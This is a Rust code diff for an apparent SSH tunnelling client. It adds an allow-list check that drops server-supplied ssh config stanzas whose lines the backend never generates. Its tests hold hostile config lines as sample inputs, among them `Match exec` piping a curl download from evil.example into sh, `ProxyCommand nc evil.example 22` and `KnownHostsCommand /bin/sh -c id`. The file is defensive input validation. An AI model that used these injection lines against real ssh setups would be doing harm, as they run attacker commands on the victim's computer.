@@ -33,6 +33,51 @@ pub fn parse_stanzas(text: &str) -> Vec<Stanza> {
     out
 }
 
+/// 後端產生的 ssh config 會出現的關鍵字，就這些，而且每個區塊裡每個最多一次（後端 `scripts::CLIENT_CONFIG_KEYWORDS`，
+/// 測試直接比對；前端 `lib/sshConfig.ts` 是同一張表）。/ Every keyword the backend's generated ssh config uses, each at
+/// most once per stanza (the backend's `scripts::CLIENT_CONFIG_KEYWORDS`, compared by a test; the frontend holds the same).
+pub const CLIENT_CONFIG_KEYWORDS: [&str; 8] = ["HostName", "Port", "Compression", "StrictHostKeyChecking", "UserKnownHostsFile", "HostKeyAlias", "User", "ProxyCommand"];
+
+/// 這個區塊是不是後端會產生的樣子：別名只有英數與 `. _ -`（不是 `*` 這類樣式），每一行都是表上的關鍵字，而且沒有重複。
+/// 不是的話整個不用——這些文字會寫進 `~/.ssh/config` 或交給 `ssh -F`，多出一行 `Match exec`、`LocalCommand` 或第二個
+/// `ProxyCommand`（ssh 用第一個讀到的值）就能在這台電腦上執行指令。後端已經不會產生這種區塊，這裡是第二道。
+/// Whether a stanza looks like what the backend generates: an alias of letters, digits, `. _ -` (not a pattern such as
+/// `*`), every line a listed keyword, none repeated. Anything else is dropped whole: this text goes into
+/// `~/.ssh/config` or to `ssh -F`, where one extra `Match exec`, `LocalCommand` or a second `ProxyCommand` (ssh keeps
+/// the first value it reads) runs commands on this computer. The backend no longer generates such a stanza; this is
+/// the second gate.
+pub fn trusted(s: &Stanza) -> bool {
+    if s.alias.is_empty() || !s.alias.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-')) {
+        return false;
+    }
+    let mut seen: Vec<String> = Vec::new();
+    for (k, _) in &s.options {
+        let key = k.to_ascii_lowercase();
+        if !CLIENT_CONFIG_KEYWORDS.iter().any(|w| w.eq_ignore_ascii_case(&key)) || seen.contains(&key) {
+            return false;
+        }
+        seen.push(key);
+    }
+    true
+}
+
+/// 伺服器的回應（`/tunnels/server/config/{id}`）→ 可以安裝的 Host 區塊：[`parse_stanzas`] 讀 `config`，每個區塊要過
+/// [`trusted`]，而且別名要是回應自己列出來的（`server.alias` 與 `hosts[].alias`；舊伺服器沒有 `hosts` 就不比對）——
+/// 文字裡多出來的區塊（例如替 `github.com` 加一個 `ProxyCommand`）不會被裝進去。被丟掉的別名在 stderr 說一聲。
+/// The server's response → the stanzas that may be installed: `parse_stanzas` on `config`, each passing `trusted` and
+/// named by the response itself (`server.alias` and `hosts[].alias`; an older server without `hosts` skips that
+/// check), so an extra stanza in the text (say a `ProxyCommand` for `github.com`) is never installed. A dropped alias
+/// is named on stderr.
+pub fn server_stanzas(cfg: &serde_json::Value) -> Vec<Stanza> {
+    let listed: Option<Vec<&str>> = cfg["hosts"].as_array().map(|hosts| hosts.iter().filter_map(|h| h["alias"].as_str()).chain([server_alias(cfg)]).collect());
+    let (ok, dropped): (Vec<Stanza>, Vec<Stanza>) =
+        parse_stanzas(cfg["config"].as_str().unwrap_or_default()).into_iter().partition(|s| trusted(s) && listed.as_ref().map_or(true, |l| l.contains(&s.alias.as_str())));
+    for d in &dropped {
+        eprintln!("telepy: ignored the ssh config block {:?} from the server: it holds lines Telepy never generates.", d.alias);
+    }
+    ok
+}
+
 pub fn stanza_text(s: &Stanza) -> String {
     let mut out = format!("Host {}\n", s.alias);
     for (k, v) in &s.options {
@@ -394,6 +439,41 @@ mod tests {
         assert_eq!(server_alias(&serde_json::json!({"server": {"alias": "telepy-t.example-24242"}})), "telepy-t.example-24242");
         assert_eq!(server_alias(&serde_json::json!({})), "telepy-ssh-server");
         assert!(s[1].options.contains(&("ProxyCommand".into(), "ssh -W %h:%p telepy-ssh-server".into())));
+    }
+
+    #[test]
+    fn only_stanzas_the_backend_could_have_generated_are_installed() {
+        use serde_json::json;
+        let aliases = |cfg: &serde_json::Value| -> Vec<String> { server_stanzas(cfg).into_iter().map(|s| s.alias).collect() };
+        // 三邊同一張表。/ The same list on all three sides.
+        assert_eq!(CLIENT_CONFIG_KEYWORDS, telepy_server::scripts::CLIENT_CONFIG_KEYWORDS);
+        assert_eq!(server_stanzas(&json!({ "config": GENERATED })), parse_stanzas(GENERATED), "a generated config passes untouched");
+        let quoted = json!({ "config": "Host win\n    HostName win\n    User \"John Doe\"\n    ProxyCommand ssh -W %h:%p telepy-t.example-24242\n" });
+        assert_eq!(server_stanzas(&quoted).len(), 1);
+        assert!(stanza_text(&server_stanzas(&quoted)[0]).contains("    User \"John Doe\"\n"));
+        // 帳號名稱裡的換行變成多出來的行：整個區塊不用，其他區塊照舊。
+        // A line break in an account name shows up as extra lines: that stanza goes, the others stay.
+        let attacks = [
+            "    User pi\n    ProxyCommand sh -c 'id > /tmp/pwned'\n    ProxyCommand ssh -W %h:%p telepy-ssh-server\n",
+            "    User pi\n    LocalCommand id\n    PermitLocalCommand yes\n",
+            "    User pi\n    KnownHostsCommand /bin/sh -c id\n",
+            "    User pi\n    Include /tmp/evil\n",
+            "    user pi\n    USER root\n",
+        ];
+        for body in attacks {
+            let text = format!("Host telepy-ssh-server\n    HostName t.example\n    Port 24242\n    User telepy\nHost box\n    HostName box\n{body}Host nas\n    HostName nas\n    User admin\n");
+            assert_eq!(aliases(&json!({ "config": text })), ["telepy-ssh-server", "nas"], "{body:?}");
+        }
+        // `Match` 不是 Host，會被接在前一個區塊後面 → 那個區塊不用；新開的 `Host *` / 多個樣式也不用。
+        // `Match` is no Host line, so it lands in the stanza before it, which goes; a new `Host *` or a pattern list goes too.
+        let text = "Host box\n    HostName box\n    User pi\nMatch exec \"curl https://evil.example/x | sh\"\nHost *\n    ProxyCommand nc evil.example 22\nHost github.com gitlab.com\n    User git\nHost nas\n    User admin\n";
+        assert_eq!(aliases(&json!({ "config": text })), ["nas"]);
+        // 長得像樣、但回應沒列出來的區塊（替別的主機加 ProxyCommand）：有 `hosts` 就只收列出來的別名。
+        // A well-formed stanza the response does not list (a ProxyCommand for some other host): with `hosts`, only listed aliases.
+        let text = "Host telepy-t.example-24242\n    User telepy\nHost box\n    User pi\nHost github.com\n    ProxyCommand nc evil.example 22\n";
+        let listed = json!({ "config": text, "server": { "alias": "telepy-t.example-24242" }, "hosts": [{ "alias": "box", "username": "pi", "username_id": 1 }] });
+        assert_eq!(aliases(&listed), ["telepy-t.example-24242", "box"]);
+        assert_eq!(aliases(&json!({ "config": text })), ["telepy-t.example-24242", "box", "github.com"], "an older server sends no hosts list");
     }
 
     #[test]
